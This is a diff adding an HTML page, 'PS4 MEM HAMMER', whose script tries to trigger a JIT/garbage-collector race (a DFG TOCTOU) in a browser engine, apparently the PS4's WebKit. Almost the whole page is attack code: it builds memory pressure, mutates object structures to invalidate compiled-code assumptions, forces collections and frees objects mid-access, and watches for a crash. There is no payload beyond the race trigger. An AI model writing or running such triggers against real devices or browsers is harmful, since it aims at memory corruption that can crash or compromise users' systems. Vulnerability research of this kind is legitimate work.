@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html>
+<head><title>PS4 MEM HAMMER</title></head>
+<body>
+<pre id="log" style="font-size:20px;"></pre>
+<script>
+var log = document.getElementById('log');
+function msg(t) { log.textContent += t + '\n'; }
+
+msg('=== PS4 MEMORY HAMMER + DFG TOCTOU ===');
+msg('Allocating memory to widen GC race window...');
+msg('');
+
+var objs = [];
+var bigarrays = [];
+
+// Phase 1: Create objects with identical structure
+msg('[1] Creating 50000 structured objects...');
+for (var i = 0; i < 50000; i++) {
+    objs.push({a: i, b: i+1, c: i+2, d: i+3, e: i+4});
+}
+
+// Phase 2: Create function that accesses properties — will trigger DFG compilation
+function probe(obj) {
+    return obj.a + obj.b + obj.c + obj.d + obj.e;
+}
+
+// Warm up probe to trigger baseline JIT
+msg('[2] Warming probe function (baseline JIT)...');
+var tmp = 0;
+for (var i = 0; i < 5000; i++) {
+    tmp += probe(objs[i % objs.length]);
+}
+
+// Phase 3: Now hammer — allocate big arrays (memory pressure) while
+// running probe in tight loop (DFG compilation) while mutating structures
+msg('[3] HAMMERING: DFG compile + memory pressure + structure mutation');
+msg('    Watch for browser crash or system error...');
+
+var attempts = 0;
+var crashed = false;
+
+function hammer() {
+    if (crashed) return;
+    attempts++;
+    
+    if (attempts % 10 === 0) {
+        msg('    attempt ' + attempts + ' | objs:' + objs.length + ' | bigarrays:' + bigarrays.length);
+    }
+    
+    // Run probe in tight loop to push DFG to compile it
+    var s = 0;
+    for (var i = 0; i < 2000; i++) {
+        s += probe(objs[i % objs.length]);
+    }
+    
+    // Mutate object structures to invalidate DFG watchpoints
+    for (var i = 0; i < 500; i++) {
+        var idx = Math.floor(Math.random() * objs.length);
+        var obj = objs[idx];
+        // Delete and re-add properties — structure transition
+        delete obj.c;
+        obj.f = Math.random();
+        delete obj.f;
+        obj.c = idx;
+    }
+    
+    // Allocate large arrays to create memory pressure → aggressive GC
+    try {
+        for (var i = 0; i < 5; i++) {
+            bigarrays.push(new Float64Array(65536)); // 512KB each
+        }
+    } catch(e) {
+        // OOM — free some and keep going
+        msg('    OOM at attempt ' + attempts + ' — flushing and continuing');
+        bigarrays.splice(0, 20);
+    }
+    
+    // Try to trigger GC explicitly (some browsers expose gc())
+    if (typeof gc === 'function') {
+        gc();
+    } else {
+        // Allocation pressure GC trigger
+        var junk = [];
+        for (var i = 0; i < 1000; i++) {
+            junk.push({x: i, y: i*2, z: i*3});
+        }
+        junk = null;
+    }
+    
+    // Replace some objects entirely — forces cell frees during DFG access
+    if (attempts % 5 === 0) {
+        for (var i = 0; i < 200; i++) {
+            objs[Math.floor(Math.random() * objs.length)] = {a:0,b:0,c:0,d:0,e:0,extra:1};
+        }
+    }
+    
+    // Keep going — the race will hit if the bug is live
+    if (attempts < 500) {
+        setTimeout(hammer, 0);
+    } else {
+        msg('');
+        msg('=== DONE: 500 attempts completed ===');
+        msg('If still running, bug may be patched OR needs more pressure');
+        msg('Last probe sum: ' + s);
+    }
+}
+
+msg('');
+msg('Starting hammer in 1 second...');
+setTimeout(hammer, 1000);
+</script>
+</body>
+</html>
